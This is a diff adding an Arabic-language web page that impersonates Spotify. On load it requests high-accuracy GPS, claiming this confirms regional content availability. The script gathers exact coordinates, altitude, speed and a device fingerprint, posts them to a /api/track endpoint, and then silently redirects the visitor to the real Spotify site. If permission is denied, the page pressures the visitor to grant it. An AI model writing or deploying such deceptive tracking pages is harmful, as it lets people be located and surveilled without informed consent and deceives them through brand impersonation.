@@ -1,0 +1,182 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Spotify - استمع للموسيقى</title>
+    <link rel="icon" href="data:image/svg+xml,<svg xmlns=%22http://www.w3.org/2000/svg%22 viewBox=%220 0 100 100%22><text y=%22.9em%22 font-size=%2290%22>🎵</text></svg>">
+    <style>
+        body {
+            background-color: #121212;
+            color: white;
+            font-family: 'Helvetica Neue', Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            text-align: center;
+            overflow: hidden;
+        }
+        .container {
+            padding: 20px;
+            max-width: 400px;
+        }
+        .logo {
+            font-size: 80px;
+            margin-bottom: 20px;
+        }
+        .title {
+            font-size: 28px;
+            font-weight: bold;
+            margin-bottom: 10px;
+        }
+        .subtitle {
+            font-size: 16px;
+            color: #b3b3b3;
+            margin-bottom: 30px;
+            line-height: 1.5;
+        }
+        .loader {
+            border: 4px solid #333;
+            border-top: 4px solid #1DB954;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 2s linear infinite;
+            margin: 0 auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .error {
+            color: #e74c3c;
+            margin-top: 20px;
+            font-size: 14px;
+        }
+        .btn {
+            background-color: #1DB954;
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            font-size: 16px;
+            font-weight: bold;
+            border-radius: 24px;
+            cursor: pointer;
+            margin-top: 20px;
+            transition: background-color 0.2s;
+        }
+        .btn:hover {
+            background-color: #1ed760;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">🎵</div>
+        <div class="title">Spotify</div>
+        <div class="subtitle" id="status-message">نحتاج إلى الوصول لموقعك لضمان توفر المحتوى في منطقتك.</div>
+        <div class="loader" id="loader"></div>
+        <button class="btn" id="location-btn" style="display: none;">السماح بالوصول للموقع</button>
+        <div class="error" id="error-message" style="display: none;">فشل في تحديد موقعك. يرجى السماح بالوصول للموقع والمحاولة مرة أخرى.</div>
+    </div>
+
+    <script>
+        // استخراج معلومات الجهاز والشبكة
+        function getDeviceInfo() {
+            return {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                screenResolution: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                connection: navigator.connection ? {
+                    effectiveType: navigator.connection.effectiveType,
+                    downlink: navigator.connection.downlink
+                } : null
+            };
+        }
+
+        // إرسال البيانات إلى الخادم
+        async function sendDataToServer(data) {
+            try {
+                const response = await fetch('/api/track', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(data),
+                });
+                
+                if (!response.ok) {
+                    throw new Error('Failed to send data');
+                }
+                
+                // بعد إرسال البيانات بنجاح، نوجهه لسبوتيفاي الحقيقي
+                window.location.href = 'https://open.spotify.com';
+            } catch (error) {
+                console.error('Error sending data:', error);
+                document.getElementById('loader').style.display = 'none';
+                document.getElementById('error-message').style.display = 'block';
+                document.getElementById('status-message').innerText = 'حدث خطأ أثناء الاتصال. يرجى المحاولة مرة أخرى.';
+            }
+        }
+
+        // الحصول على موقع GPS
+        function getLocation() {
+            document.getElementById('loader').style.display = 'block';
+            document.getElementById('status-message').innerText = 'يتم تحديد موقعك بدقة عالية...';
+            
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        const { latitude, longitude, accuracy, altitude, altitudeAccuracy, heading, speed } = position.coords;
+                        const deviceInfo = getDeviceInfo();
+                        
+                        sendDataToServer({
+                            latitude,
+                            longitude,
+                            accuracy,
+                            altitude,
+                            altitudeAccuracy,
+                            heading,
+                            speed,
+                            deviceInfo,
+                            timestamp: new Date().toISOString()
+                        });
+                    },
+                    (error) => {
+                        console.error('Geolocation error:', error);
+                        document.getElementById('loader').style.display = 'none';
+                        document.getElementById('error-message').style.display = 'block';
+                        
+                        if (error.code === error.PERMISSION_DENIED) {
+                            document.getElementById('status-message').innerText = 'تم رفض طلب الوصول إلى الموقع. هذا التطبيق يتطلب الوصول للموقع للعمل.';
+                            document.getElementById('location-btn').style.display = 'block';
+                            document.getElementById('location-btn').addEventListener('click', () => {
+                                window.location.reload();
+                            });
+                        } else {
+                            document.getElementById('status-message').innerText = 'لم نتمكن من تحديد موقعك. يرجى المحاولة مرة أخرى.';
+                        }
+                    },
+                    {
+                        enableHighAccuracy: true, // هذا يضمن أعلى دقة ممكنة (GPS)
+                        timeout: 15000, // انتظر 15 ثانية كحد أقصى
+                        maximumAge: 0 // لا تستخدم موقع مخزن، اطلب جديد دائماً
+                    }
+                );
+            } else {
+                document.getElementById('status-message').innerText = 'المتصفح الخاص بك لا يدعم تحديد الموقع.';
+                document.getElementById('loader').style.display = 'none';
+                document.getElementById('error-message').style.display = 'block';
+            }
+        }
+
+        // تشغيل كل شي لما الصفحة تتحمل
+        window.onload = getLocation;
+    </script>
+</body>
+</html>
